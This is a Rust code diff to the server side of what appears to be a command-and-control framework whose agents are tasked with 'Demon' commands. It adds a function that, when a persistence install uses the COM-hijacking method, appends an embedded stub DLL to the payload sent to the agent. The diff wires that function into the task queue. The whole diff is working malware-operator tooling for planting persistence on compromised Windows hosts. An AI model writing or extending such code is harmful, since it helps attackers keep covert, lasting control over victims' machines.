@@ -881,6 +881,28 @@ impl Core {
         Ok(AgentPacketRing { agent_id: agent_hex, n, frames })
     }
 
+    /// COM 劫持（method 7）安装时，把 master 端的 stub DLL 追加到 payload 尾部：
+    /// `[len u32 LE][dll bytes]`。agent 不再内嵌这个 DLL。
+    fn append_com_stub_if_needed(
+        command_id: u32,
+        mut payload: Vec<u8>,
+    ) -> Result<Vec<u8>, ToolError> {
+        const COM_HIJACK_METHOD: u32 = 7;
+        const PERSIST_INSTALL: u32 = 0;
+        const COM_STUB_DLL: &[u8] = include_bytes!("../../../assets/com_stub.dll");
+        if command_id != u32::from(DemonCommand::CommandPersist) || payload.len() < 8 {
+            return Ok(payload);
+        }
+        let method = u32::from_le_bytes([payload[0], payload[1], payload[2], payload[3]]);
+        let op = u32::from_le_bytes([payload[4], payload[5], payload[6], payload[7]]);
+        if method != COM_HIJACK_METHOD || op != PERSIST_INSTALL {
+            return Ok(payload);
+        }
+        payload.extend_from_slice(&(COM_STUB_DLL.len() as u32).to_le_bytes());
+        payload.extend_from_slice(COM_STUB_DLL);
+        Ok(payload)
+    }
+
     /// 直接按原始二进制载荷把一条 agent 任务入队（零 Base64，供 Tauri 2 二进制 IPC 调用）。
     ///
     /// 2600（输入批次）与 2610（剪贴板）在入队前用 `red_cell_common` 原生编解码器校验；
@@ -898,6 +920,9 @@ impl Core {
             .get(parsed_agent_id)
             .await
             .ok_or_else(|| ToolError::not_found(format!("agent `{agent_id}` 不存在")))?;
+
+        // COM 劫持安装：追加 master 端的 stub DLL（agent 内不再携带该资产）。
+        let payload = Self::append_com_stub_if_needed(command_id, payload)?;
 
         if command_id == u32::from(DemonCommand::CommandInput) {
             red_cell_common::input::decode(&payload).map_err(|error| {
